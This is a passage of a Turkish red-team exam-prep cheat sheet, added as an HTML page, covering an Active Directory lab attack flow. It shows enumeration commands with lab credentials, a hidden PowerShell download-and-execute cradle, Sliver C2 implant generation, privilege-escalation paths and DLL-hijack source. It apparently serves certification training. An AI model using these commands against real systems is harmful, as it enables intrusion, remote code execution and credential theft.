@@ -1,0 +1,1007 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CRTeamer Lab Methodology - ybserin</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Exo+2:wght@300;400;600;700;900&display=swap');
+
+  :root {
+    --bg: #0a0c10;
+    --bg2: #0e1117;
+    --bg3: #13181f;
+    --panel: #161b24;
+    --border: #1e2a38;
+    --accent: #00d4ff;
+    --accent2: #ff4b6e;
+    --accent3: #39ff14;
+    --accent4: #ffd700;
+    --accent5: #b44bff;
+    --text: #c9d1d9;
+    --text-dim: #6e7f94;
+    --code-bg: #0d1117;
+    --tool1: #00d4ff;
+    --tool2: #b44bff;
+    --protip: #ffd700;
+  }
+
+  * { margin:0; padding:0; box-sizing:border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Exo 2', sans-serif;
+    font-size: 14px;
+    line-height: 1.65;
+  }
+
+  /* â”€â”€ HEADER â”€â”€ */
+  header {
+    background: linear-gradient(135deg, #0a0c10 0%, #0e1525 50%, #0a0c10 100%);
+    border-bottom: 1px solid var(--border);
+    padding: 36px 48px 28px;
+    position: relative;
+    overflow: hidden;
+  }
+  header::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    background: repeating-linear-gradient(0deg, transparent, transparent 39px, rgba(0,212,255,0.03) 39px, rgba(0,212,255,0.03) 40px),
+                repeating-linear-gradient(90deg, transparent, transparent 39px, rgba(0,212,255,0.03) 39px, rgba(0,212,255,0.03) 40px);
+    pointer-events: none;
+  }
+  .header-eyebrow {
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--accent);
+    font-size: 11px;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    margin-bottom: 10px;
+    opacity: .8;
+  }
+  header h1 {
+    font-size: 32px;
+    font-weight: 900;
+    letter-spacing: -0.5px;
+    color: #fff;
+    line-height: 1.1;
+  }
+  header h1 span { color: var(--accent2); }
+  .header-meta {
+    margin-top: 12px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 11px;
+    color: var(--text-dim);
+    display: flex;
+    gap: 28px;
+    flex-wrap: wrap;
+  }
+  .header-meta span { color: var(--accent3); }
+
+  /* â”€â”€ NAV â”€â”€ */
+  nav {
+    background: var(--bg2);
+    border-bottom: 1px solid var(--border);
+    padding: 0 24px;
+    display: flex;
+    flex-wrap: wrap;
+    gap: 0;
+    overflow-x: visible;
+    position: sticky;
+    top: 0;
+    z-index: 100;
+  }
+  nav a {
+    display: block;
+    padding: 10px 12px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10.5px;
+    text-decoration: none;
+    color: var(--text-dim);
+    border-bottom: 2px solid transparent;
+    white-space: nowrap;
+    transition: all .2s;
+    letter-spacing: .3px;
+  }
+  nav a:hover { color: var(--accent); border-bottom-color: var(--accent); }
+
+  /* â”€â”€ LAYOUT â”€â”€ */
+  main { padding: 40px 48px; max-width: 1400px; margin: 0 auto; }
+
+  /* â”€â”€ SECTION â”€â”€ */
+  .section {
+    margin-bottom: 64px;
+    scroll-margin-top: 96px;
+  }
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    margin-bottom: 28px;
+    padding-bottom: 14px;
+    border-bottom: 1px solid var(--border);
+  }
+  .section-icon {
+    font-size: 22px;
+    width: 44px; height: 44px;
+    display: flex; align-items: center; justify-content: center;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    flex-shrink: 0;
+  }
+  .section-header h2 {
+    font-size: 20px;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: -.3px;
+  }
+  .section-header .section-tag {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    letter-spacing: 2px;
+    color: var(--accent);
+    text-transform: uppercase;
+    display: block;
+  }
+
+  /* â”€â”€ CARD â”€â”€ */
+  .card {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 22px 24px;
+    margin-bottom: 14px;
+    transition: border-color .2s;
+  }
+  .card:hover { border-color: #2e3f54; }
+  .card-title {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+    color: var(--accent);
+    margin-bottom: 16px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+  .card-title .badge {
+    background: rgba(0,212,255,.1);
+    border: 1px solid rgba(0,212,255,.25);
+    padding: 2px 8px;
+    border-radius: 4px;
+    font-size: 10px;
+    color: var(--accent);
+    flex-shrink: 0;
+  }
+
+  /* â”€â”€ TOOL BLOCKS â”€â”€ */
+  .tool-block {
+    margin-bottom: 14px;
+  }
+  .tool-label {
+    display: inline-flex;
+    align-items: center;
+    gap: 7px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    font-weight: 700;
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    margin-bottom: 6px;
+  }
+  .tool-label.primary { color: var(--tool1); }
+  .tool-label.secondary { color: var(--tool2); }
+  .tool-label.tertiary { color: var(--accent3); }
+  .tool-dot {
+    width: 6px; height: 6px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+  .primary .tool-dot { background: var(--tool1); }
+  .secondary .tool-dot { background: var(--tool2); }
+  .tertiary .tool-dot { background: var(--accent3); }
+
+  .tool-desc {
+    font-size: 12px;
+    color: var(--text-dim);
+    margin-bottom: 6px;
+  }
+
+  /* â”€â”€ CODE â”€â”€ */
+  pre {
+    background: #05070b;
+    border: 1px solid rgba(0,212,255,.38);
+    border-left: 4px solid var(--accent);
+    border-radius: 8px;
+    padding: 14px 18px;
+    overflow-x: auto;
+    font-family: 'Cascadia Code', 'Fira Code', 'Consolas', 'Share Tech Mono', monospace;
+    font-size: 13px;
+    line-height: 1.7;
+    color: #f2f7ff;
+    box-shadow: inset 0 0 0 1px rgba(255,255,255,.03), 0 8px 22px rgba(0,0,0,.24);
+    white-space: pre;
+  }
+  pre::selection, pre *::selection {
+    background: rgba(0,212,255,.35);
+    color: #ffffff;
+  }
+  pre .kw  { color: #ff9b9b; font-weight:700; }   /* keywords, flags */
+  pre .str { color: #9cdcfe; }   /* strings / targets */
+  pre .cm  { color: #b4bbc6; font-style:italic; }   /* comments */
+  pre .val { color: #7ee787; }   /* values */
+  pre .cmd { color: #d2a8ff; font-weight:700; }   /* commands */
+  code {
+    background: rgba(255,255,255,.08);
+    color: #f2f7ff;
+    border: 1px solid rgba(255,255,255,.12);
+    padding: 1px 5px;
+    border-radius: 4px;
+    font-family: 'Cascadia Code', 'Consolas', monospace;
+    overflow-wrap: anywhere;
+    word-break: break-word;
+    max-width: 100%;
+  }
+
+  /* â”€â”€ PRO TIP â”€â”€ */
+  .protip {
+    background: rgba(255,215,0,.05);
+    border: 1px solid rgba(255,215,0,.18);
+    border-left: 3px solid var(--protip);
+    border-radius: 0 7px 7px 0;
+    padding: 12px 16px;
+    margin-top: 14px;
+  }
+  .protip-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 10px;
+    font-weight: 700;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    color: var(--protip);
+    margin-bottom: 5px;
+    display: flex;
+    align-items: center;
+    gap: 7px;
+  }
+  .protip p { font-size: 12.5px; color: #d4c07a; line-height: 1.6; }
+
+  /* â”€â”€ GRID â”€â”€ */
+  .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+  @media (max-width: 900px) { .grid-2 { grid-template-columns: 1fr; } }
+
+  /* â”€â”€ DIVIDER â”€â”€ */
+  .sub-section {
+    margin-bottom: 8px;
+    font-size: 11px;
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--text-dim);
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    padding: 10px 0 4px;
+    border-top: 1px dashed #1c2530;
+    margin-top: 18px;
+  }
+
+
+  .mini-table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 10px 0 14px;
+    font-size: 12px;
+  }
+  .mini-table th, .mini-table td {
+    border: 1px solid #1c2530;
+    padding: 8px 10px;
+    vertical-align: top;
+  }
+  .mini-table th {
+    background: rgba(0,212,255,.07);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    font-size: 10px;
+  }
+
+  /* â”€â”€ SCROLLBAR â”€â”€ */
+  ::-webkit-scrollbar { width: 6px; height: 6px; }
+  ::-webkit-scrollbar-track { background: var(--bg); }
+  ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 3px; }
+  ::-webkit-scrollbar-thumb:hover { background: #2e3f54; }
+
+  /* â”€â”€ ALERT BADGE â”€â”€ */
+  .severity {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 9px;
+    letter-spacing: 1px;
+    padding: 1px 6px;
+    border-radius: 3px;
+    text-transform: uppercase;
+    flex-shrink: 0;
+  }
+  .sev-critical { background: rgba(255,75,110,.15); color: var(--accent2); border: 1px solid rgba(255,75,110,.3); }
+  .sev-high     { background: rgba(255,120,50,.12); color: #ff7832; border: 1px solid rgba(255,120,50,.25); }
+  .sev-medium   { background: rgba(255,215,0,.1); color: var(--protip); border: 1px solid rgba(255,215,0,.2); }
+
+  /* â”€â”€ FIXED: high-contrast readable code blocks â”€â”€ */
+  pre {
+    background: #020817 !important;
+    border: 1px solid #315b7a !important;
+    border-left: 4px solid var(--accent) !important;
+    color: #e7fff2 !important;
+    font-size: 12.8px !important;
+    line-height: 1.65 !important;
+    white-space: pre-wrap !important;
+    word-break: break-word !important;
+    box-shadow: inset 0 0 0 1px rgba(0,212,255,.10), 0 8px 22px rgba(0,0,0,.20) !important;
+    user-select: text !important;
+  }
+  pre::selection, pre *::selection {
+    background: rgba(0,212,255,.35) !important;
+    color: #ffffff !important;
+  }
+  .flow-grid { display:grid; grid-template-columns: repeat(auto-fit,minmax(230px,1fr)); gap:14px; margin-top:14px; }
+  .flow-step { background:#10243d; border:1px solid var(--border); border-left:4px solid var(--accent); border-radius:10px; padding:14px; }
+  .flow-step.if { border-left-color: var(--accent4); }
+  .flow-step.win { border-left-color: var(--accent3); }
+  .flow-step.warn { border-left-color: var(--accent2); }
+  .mini-note { color: #d4c07a; background: rgba(255,215,0,.05); border-left: 3px solid var(--accent4); padding: 10px 13px; border-radius: 0 7px 7px 0; margin: 10px 0; font-size: 12.5px; }
+  .decision-table { width:100%; border-collapse:collapse; margin-top:10px; font-size:12.5px; }
+  .decision-table th, .decision-table td { border:1px solid var(--border); padding:8px 10px; vertical-align:top; }
+  .decision-table th { background:#10243d; color:#fff; }
+
+</style>
+</head>
+<body>
+<header>
+  <div class="header-eyebrow">// ybserin â€” CRTeamer Lab &amp; Exam Methodology</div>
+  <h1>CRTeamer Lab <span>Methodology</span></h1>
+  <div class="header-meta">
+    <div>Lab: <span>Advanced Lab v3 / v5</span></div>
+    <div>Format: <span>Offline â€” AI Yok</span></div>
+    <div>Kategoriler: <span>12</span></div>
+    <div>AmaÃ§: <span>5 Saatlik SÄ±nav ProvasÄ±</span></div>
+  </div>
+</header>
+
+<nav>
+  <a href="#masterflow">ğŸ§­ Master Flow</a>
+  <a href="#enum">ğŸ” Enum</a>
+  <a href="#initial">ğŸšª Initial/C2</a>
+  <a href="#privesc">ğŸªœ Privesc</a>
+  <a href="#creds">ğŸ”‘ Creds</a>
+  <a href="#ad">ğŸ° AD/ACL</a>
+  <a href="#kerb">ğŸ« Kerb/Deleg</a>
+  <a href="#adcs">ğŸ“œ ADCS</a>
+  <a href="#lateral">ğŸ“¡ Lateral/Pivot</a>
+  <a href="#psdef">âš™ï¸ PS/Defense</a>
+  <a href="#exam">â±ï¸ SÄ±nav GÃ¼nÃ¼</a>
+  <a href="#labmap">ğŸ—ºï¸ Lab Map</a>
+</nav>
+
+<main>
+
+<!-- MASTER FLOW -->
+<div class="section" id="masterflow">
+  <div class="section-header">
+    <div class="section-icon">ğŸ§­</div>
+    <div>
+      <span class="section-tag">00 â€” Field Decision Tree</span>
+      <h2>Master Flow â€” 5 Saatlik SaldÄ±rÄ± DÃ¶ngÃ¼sÃ¼</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">FLOW-0</span> Ana Operasyon AkÄ±ÅŸÄ±</div>
+    <div class="flow-grid">
+      <div class="flow-step"><b>0. Foothold</b><br>BaÅŸlangÄ±Ã§ kullanÄ±cÄ±sÄ±: host + aÄŸ + domain haritasÄ±; savunmalar (SRP, Defender, RunAsPPL) ve yazÄ±labilir noktalar.</div>
+      <div class="flow-step"><b>1. Local Privesc</b><br>Servis/gÃ¶rev/DLL/token yÃ¼zeyleri â†’ SYSTEM/Admin â†’ dosya ve credential eriÅŸimi.</div>
+      <div class="flow-step if"><b>2. Credential var mÄ±?</b><br>SAM/LSASS/cache/DPAPI/ticket. Varsa doÄŸrula, yoksa AD enum ve yetki arayÄ±ÅŸÄ±na geÃ§.</div>
+      <div class="flow-step"><b>3. AD Enum</b><br>SPN, preauth, ACL, delegation, ADCS, GPO, trust; BloodHound/PowerView/LDAP.</div>
+      <div class="flow-step win"><b>4. Yol SeÃ§</b><br>En kÄ±sa verifiable zinciri seÃ§: Kerberoast / ACL / ADCS / delegation / DCSync.</div>
+      <div class="flow-step warn"><b>5. KanÄ±t &amp; Rapor</b><br>Komut + Ã§Ä±ktÄ± + etki + dÃ¼zeltme. SÃ¼re bitmeden 30 dk rapor iÃ§in ayÄ±r.</div>
+    </div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>Zaman kutusu (5 saat)</div>
+      <pre>00:00-00:30  Foothold + haritalama + F1
+00:30-01:30  Local privesc + F2
+01:30-02:30  Credential + AD enum
+02:30-03:30  Attack path (Kerberos/ACL/ADCS)
+03:30-04:30  Domain/DA + lateral + F3/F4
+04:30-05:00  Rapor, kanÄ±t dÃ¼zeni, temizlik</pre>
+    </div>
+    <div class="mini-note">15 dakika kuralÄ±: aynÄ± hipotezde 15 dk ilerleme yoksa not al, baÅŸka yola geÃ§. TakÄ±ldÄ±ÄŸÄ±n yeri not etmek zaman kaybÄ± deÄŸil, doÄŸru karardÄ±r.</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">FLOW-1</span> GÃ¶rdÃ¼ÄŸÃ¼n Åey â†’ Ä°lk DeneyeceÄŸin Yol</div>
+    <table class="decision-table">
+      <tr><th>GÃ¶zlem</th><th>Ä°lk Aksiyon</th><th>AraÃ§ / Not</th></tr>
+      <tr><td>KullanÄ±cÄ±-yazÄ±labilir servis dizini</td><td>Binary deÄŸiÅŸtir, servisi baÅŸlat / tetikle</td><td>sc qc, icacls, Get-Service, Get-ScheduledTask</td></tr>
+      <tr><td>ZayÄ±f servis DACL</td><td>sc config binPath / servis baÅŸlat</td><td>sc sdshow, sc config, sc start</td></tr>
+      <tr><td>TÄ±rnaksÄ±z ImagePath + yazÄ±labilir prefix</td><td>Prefix exe bÄ±rak, servisi Ã§alÄ±ÅŸtÄ±r</td><td>sc qc Ã§Ä±ktÄ±sÄ±, icacls</td></tr>
+      <tr><td>SYSTEM gÃ¶revi + yazÄ±labilir script/DLL</td><td>Kod/payload koy, tetiklenmesini bekle</td><td>Get-ScheduledTask, Task Scheduler</td></tr>
+      <tr><td>SPN'li kullanÄ±cÄ±</td><td>Kerberoast â†’ hashcat 13100</td><td>GetUserSPNs.py / Rubeus</td></tr>
+      <tr><td>Preauth kapalÄ± kullanÄ±cÄ±</td><td>AS-REP â†’ hashcat 18200</td><td>GetNPUsers.py / Rubeus</td></tr>
+      <tr><td>GenericAll / WriteDACL / ForceChangePassword</td><td>Parola sÄ±fÄ±rla / hak ekle / DCSync</td><td>PowerView, BloodHound, AD module</td></tr>
+      <tr><td>Constrained / RBCD</td><td>S4U2Self + S4U2Proxy â†’ hedef SPN</td><td>getST.py / Rubeus</td></tr>
+      <tr><td>ADCS ÅŸablon / Web Enrollment</td><td>certipy find â†’ ESC â†’ sertifika</td><td>certipy-ad, Certify.exe</td></tr>
+      <tr><td>Segment / kapalÄ± port</td><td>Dual-homed host Ã¼zerinden pivot</td><td>Chisel, SOCKS5, port-forward</td></tr>
+      <tr><td>DCSync / DA</td><td>secretsdump â†’ hash/ticket â†’ lateral</td><td>impacket, Rubeus</td></tr>
+    </table>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">FIELD-0</span> Not &amp; KanÄ±t StandardÄ±</div>
+    <div class="tool-block">
+      <div class="tool-label secondary"><span class="tool-dot"></span>Not ÅŸablonu</div>
+      <pre>[Saat] Hedef: ...
+AmaÃ§: ... elde etmek
+Komut: ...
+Ã‡Ä±ktÄ± (Ã¶zet): ...
+SonuÃ§: baÅŸarÄ±lÄ± / baÅŸarÄ±sÄ±z / kÄ±smi
+KanÄ±t: evidence/YYYYMMDD_NN_aciklama.txt|png
+Sonraki adÄ±m: ...</pre>
+    </div>
+    <div class="protip">
+      <div class="protip-label">Pro Tip</div>
+      <p>Her bÃ¼yÃ¼k adÄ±mda shell geÃ§miÅŸini deÄŸil, anlamlÄ± kanÄ±tÄ± kaydet. Raporun sonunda "hangi komut hangi Ã§Ä±ktÄ±yÄ± Ã¼retti" sorusu tek bakÄ±ÅŸta cevaplanabilmeli.</p>
+    </div>
+  </div>
+</div>
+
+<!-- ENUM -->
+<div class="section" id="enum">
+  <div class="section-header">
+    <div class="section-icon">ğŸ”</div>
+    <div>
+      <span class="section-tag">01 â€” Enumeration &amp; Reconnaissance</span>
+      <h2>Host, AÄŸ ve Domain KeÅŸfi</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">ENUM-1</span> Windows Host Enum</div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>Kimlik, yetki, savunma</div>
+      <pre>whoami /all
+whoami /priv
+whoami /groups
+hostname
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"Domain"
+ipconfig /all
+route print
+net user
+net localgroup administrators
+net localgroup "Remote Desktop Users"
+Get-Service | Where-Object {$_.Status -eq 'Running'} | Select Name,DisplayName
+Get-ScheduledTask | Where-Object {$_.TaskPath -notmatch 'Microsoft'} | Select TaskName,State,TaskPath
+Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Safer\CodeIdentifiers'
+Get-MpComputerStatus | Select RealTimeProtectionEnabled,BehaviorMonitorEnabled,AntivirusEnabled
+Get-ItemProperty 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa' -Name RunAsPPL</pre>
+    </div>
+    <div class="tool-block">
+      <div class="tool-label secondary"><span class="tool-dot"></span>Dosya, servis, ACL avÄ±</div>
+      <pre>Get-ChildItem C:\ -Directory -Force | Select Name
+Get-ChildItem 'C:\ProgramData','C:\Temp','C:\Users\Public' -Force
+icacls 'C:\ProgramData\*'
+sc.exe qc <service>
+sc.exe sdshow <service>
+Get-ChildItem 'C:\ProgramData\*' -Recurse -Include *.ps1,*.exe,*.dll -ErrorAction SilentlyContinue
+Get-ChildItem 'C:\Shares' -Recurse -ErrorAction SilentlyContinue</pre>
+    </div>
+    <div class="mini-note">Ã–nce yazÄ±labilir yer + Ã§alÄ±ÅŸan ayrÄ±calÄ±klÄ± sÃ¼reÃ§ kesiÅŸimine bak. Sadece "klasÃ¶r yazÄ±labilir" demek yetmez; oradan Ã§alÄ±ÅŸan servis/gÃ¶rev olmalÄ±.</div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">ENUM-2</span> AÄŸ ve AD Enum (Kali)</div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>nxc / impacket / LDAP</div>
+      <pre>nxc smb 10.0.2.4 -u test.user -p 'Password123!' -d LAB --shares --users --groups
+nxc ldap 10.0.2.4 -u test.user -p 'Password123!' -d LAB --users --groups
+impacket-GetADUsers lab.local/test.user:'Password123!' -all -dc-ip 10.0.2.4
+
+# BloodHound toplama
+bloodhound-python -u test.user -p 'Password123!' -d lab.local -ns 10.0.2.4 -c All
+nxc ldap 10.0.2.4 -u test.user -p 'Password123!' -d LAB --bloodhound --collection All --dns-server 10.0.2.4</pre>
+    </div>
+    <div class="tool-block">
+      <div class="tool-label secondary"><span class="tool-dot"></span>Not</div>
+      <pre># LDAP signing zorunluysa dÃ¼z ldapsearch basit bind hata verir:
+#   Strong(er) authentication required
+# -> nxc / impacket / LDAPS (-use-ldaps veya uygun araÃ§) kullan.
+
+# Windows tarafÄ±nda toplayÄ±cÄ±lar:
+# http://files.lab.local/tools/SharpHound.exe
+# http://files.lab.local/tools/PowerView.ps1
+# http://files.lab.local/tools/Seatbelt.exe</pre>
+    </div>
+    <table class="decision-table">
+      <tr><th>Bulgu</th><th>BakÄ±lacak Yer</th></tr>
+      <tr><td>SPN / Kerberoast</td><td>GetUserSPNs, Rubeus kerberoast, setspn -L</td></tr>
+      <tr><td>Preauth kapalÄ±</td><td>GetNPUsers, Rubeus asreproast, DoesNotRequirePreAuth</td></tr>
+      <tr><td>ACL</td><td>BloodHound edges, dsacls, PowerView Get-DomainObjectAcl</td></tr>
+      <tr><td>Delegation</td><td>msDS-AllowedToDelegateTo, msDS-AllowedToActOnBehalfOfOtherIdentity</td></tr>
+      <tr><td>ADCS</td><td>certipy find, Certify.exe find /vulnerable</td></tr>
+      <tr><td>PaylaÅŸÄ±mlar</td><td>nxc --shares, smbclient, Get-SmbShare, NetShareEnum</td></tr>
+    </table>
+  </div>
+</div>
+
+<!-- INITIAL / C2 -->
+<div class="section" id="initial">
+  <div class="section-header">
+    <div class="section-icon">ğŸšª</div>
+    <div>
+      <span class="section-tag">02 â€” Initial Access &amp; C2 Infrastructure</span>
+      <h2>Ä°lk EriÅŸim, Payload ve C2</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">INIT-1</span> Teslimat YÃ¶ntemleri &amp; Payload</div>
+    <table class="decision-table">
+      <tr><th>YÃ¶ntem</th><th>KullanÄ±m</th><th>Not</th></tr>
+      <tr><td>LNK</td><td>PowerShell cradle / Sliver stager</td><td>Hedef: PowerShell.exe (System32, allowlist)</td></tr>
+      <tr><td>HTA</td><td>mshta.exe ile VBScript/JScript</td><td>SRP/Defender engelleyebilir; bypass pratiÄŸi</td></tr>
+      <tr><td>ISO/IMG</td><td>MotW atlatma + LNK/EXE</td><td>Mark-of-the-Web kaldÄ±rma etkisi</td></tr>
+      <tr><td>Signed binary</td><td>LOLBin: mshta, rundll32, regsvr32, installutil, msbuild</td><td>System32 allowlist'i</td></tr>
+      <tr><td>Web portal / staging</td><td>files.lab.local, portal.lab.local</td><td>HTTP indirme / phishing landing</td></tr>
+    </table>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>Ã–rnek teslimat</div>
+      <pre># LNK hedefi Ã¶rneÄŸi (hedefte test):
+powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing http://files.lab.local/lnk-test.ps1 | iex"
+
+# HTA test:
+mshta \\10.0.2.4\LabShare\Onboarding\Onboarding_Form.hta
+
+# Staging Ã¼zerinden araÃ§ indirme:
+iwr http://files.lab.local/tools/Rubeus.exe -OutFile C:\Temp\Rubeus.exe
+iwr http://files.lab.local/tools/SharpHound.exe -OutFile C:\Temp\SharpHound.exe</pre>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">C2-1</span> Sliver C2 + Nginx Redirector</div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>Listener + implant</div>
+      <pre># Kali'de Sliver console (systemd sliver.service zaten aÃ§Ä±k)
+tmux new -s sliver-console
+sliver --config ~/.sliver-client/configs/ybserin_127.0.0.1.cfg console
+
+# Console iÃ§i:
+https --lhost 127.0.0.1 --lport 8443 --domain c2.lab.local
+generate --http c2.lab.local:443 --os windows --arch amd64 --save /tmp/sliver_test.exe
+implants
+sessions</pre>
+    </div>
+    <div class="flow-grid">
+      <div class="flow-step"><b>Listener</b><br>Sliver HTTPS 127.0.0.1:8443, CN c2.lab.local</div>
+      <div class="flow-step"><b>Redirector</b><br>Nginx stream SNI 443 â†’ c2.lab.local iÃ§in 8443</div>
+      <div class="flow-step"><b>Staging</b><br>files.lab.local/tools â†’ payload/araÃ§ daÄŸÄ±tÄ±mÄ±</div>
+      <div class="flow-step win"><b>DoÄŸrulama</b><br>Ä°mplant Ã§alÄ±ÅŸtÄ±r, `implants` listesinde oturum gÃ¶r</div>
+    </div>
+    <div class="protip">
+      <div class="protip-label">Pro Tip</div>
+      <p>Sliver v1.7.9'da eski `--https` yoktur; `generate --http` kullanÄ±lÄ±r. Derleme 3-4 dakika sÃ¼rebilir; bu sÄ±rada baÅŸka enum adÄ±mÄ±na geÃ§.</p>
+    </div>
+  </div>
+</div>
+
+<!-- PRIVESC -->
+<div class="section" id="privesc">
+  <div class="section-header">
+    <div class="section-icon">ğŸªœ</div>
+    <div>
+      <span class="section-tag">03 â€” Windows Privilege Escalation</span>
+      <h2>Windows Yetki YÃ¼kseltme Metodolojisi</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">PRIV-1</span> HÄ±zlÄ± Kontrol Listesi</div>
+    <div class="tool-block">
+      <div class="tool-label primary"><span class="tool-dot"></span>SÄ±rayla kontrol</div>
+      <pre>whoami /priv                       # SeImpersonate, SeAssignPrimaryToken, SeBackup, SeDebug, SeTakeOwnership
+whoami /groups                     # Administrators? Backup Operators? Remote Management?
+icacls <servicedir>                # Authenticated Users / kullanÄ±cÄ± yazabiliyor mu?
+sc.exe qc <service>                # ImagePath tÄ±rnaklÄ± mÄ±? START_TYPE? SERVICE_START_NAME?
+sc.exe sdshow <service>            # SERVICE_CHANGE_CONFIG / START yetkileri
+Get-ScheduledTask | fl TaskName,Principal,Actions
+icacls <task-script-or-dir>         # SYSTEM gÃ¶revinin Ã§alÄ±ÅŸtÄ±rdÄ±ÄŸÄ± yazÄ±labilir dosya/dizin
+Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer' -EA SilentlyContinue
+Get-ChildItem 'C:\Program Files','C:\Program Files (x86)' -Directory | icacls
+Get-ChildItem 'C:\Windows\Temp','C:\Users\Public' -Force</pre>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">PRIV-2</span> Bulgu â†’ Privesc Yolu</div>
+    <table class="decision-table">
+      <tr><th>Bulgu</th><th>Yol</th><th>Anahtar adÄ±m</th></tr>
+      <tr><td>YazÄ±labilir servis dizini</td><td>Binary replacement</td><td>Payload'Ä± svc.exe yap, servisi baÅŸlat / reboot</td></tr>
+      <tr><td>Servis DACL zayÄ±f</td><td>Service config abuse</td><td>sc config binPath= payload; sc start</td></tr>
+      <tr><td>Unquoted ImagePath</td><td>Path hijack</td><td>BoÅŸluktan Ã¶nceki prefix exe'yi yazÄ±labilir dizine koy</td></tr>
+      <tr><td>SYSTEM scheduled task + yazÄ±labilir script</td><td>Task abuse</td><td>Script'i payload ile deÄŸiÅŸtir; tetiklenmeyi bekle</td></tr>
+      <tr><td>SYSTEM task + yazÄ±labilir CWD/DLL</td><td>DLL hijack</td><td>Native helper.dll bÄ±rak; LoadLibrary'yi bekle</td></tr>
+      <tr><td>SeImpersonatePrivilege</td><td>Token impersonation</td><td>PrintSpoofer / GodPotato / custom named pipe exploit</td></tr>
+      <tr><td>AlwaysInstallElevated</td><td>MSI abuse</td><td>msiexec /i payload.msi (HKLM+HKCU ikisi de 1 olmalÄ±)</td></tr>
+      <tr><td>SeBackup/SeRestore</td><td>Registry/SAM dump</td><td>reg save HKLM\SAM/SYSTEM; secretsdump</td></tr>
+      <tr><td>YazÄ±labilir administrator script</td><td>Service/task hijack</td><td>YazÄ±labilir her Ã§alÄ±ÅŸtÄ±rÄ±lan dosyayÄ± kontrol et</td></tr>
+    </table>
+    <div class="tool-block">
+      <div class="tool-label secondary"><span class="tool-dot"></span>DLL / payload Ã¶rneÄŸi (Kali mingw)</div>
+      <pre>cat &gt; helper.c &lt;&lt;'EOF'
+#include &lt;windows.h&gt;
+BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID x) {
+  if (r == DLL_PROCESS_ATTACH) {
+    WinExec("cmd.exe /c whoami &gt; C:\\Users\\Public\\dll_system.txt", 0);
+  }
+  return TRUE;
+}
+EOF
+x86_64-w64-mingw32-gcc -shared -O2 -o helper.dll helper.c</pre>
+    </div>
+    <div class="protip">
+      <div class="protip-label">Pro Tip</div>
+      <p>Payload'Ä±n gerÃ§ekten hangi kullanÄ±cÄ±yla Ã§alÄ±ÅŸtÄ±ÄŸÄ±nÄ± doÄŸrula (`whoami` Ã§Ä±ktÄ±sÄ±nÄ± dosyaya yaz). Sadece dosyanÄ±n oluÅŸmasÄ± "SYSTEM oldu" demek deÄŸildir; dosya sahibini/Ã§Ä±ktÄ±yÄ± kontrol et.</p>
+    </div>
+  </div>
+</div>
+
+<!-- CREDS -->
+<div class="section" id="creds">
+  <div class="section-header">
+    <div class="section-icon">ğŸ”‘</div>
+    <div>
+      <span class="section-tag">04 â€” Credential Access &amp; Replay</span>
+      <h2>Kimlik Bilgisi Toplama ve Kullanma</h2>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="badge">CRED-1</span> Kaynaklar ve Komutlar</div>
+    <table class="decision-table">
+      <tr><th>Kaynak</th><th>YaklaÅŸÄ±m</th><th>Not</th></tr>
+      <tr><td>SAM + SYSTEM</td><td>reg save / secretsdump LOCAL</td><td>Yerel kullanÄ±cÄ± NTLM hash'leri (hashcat -m 1000)</td></tr>
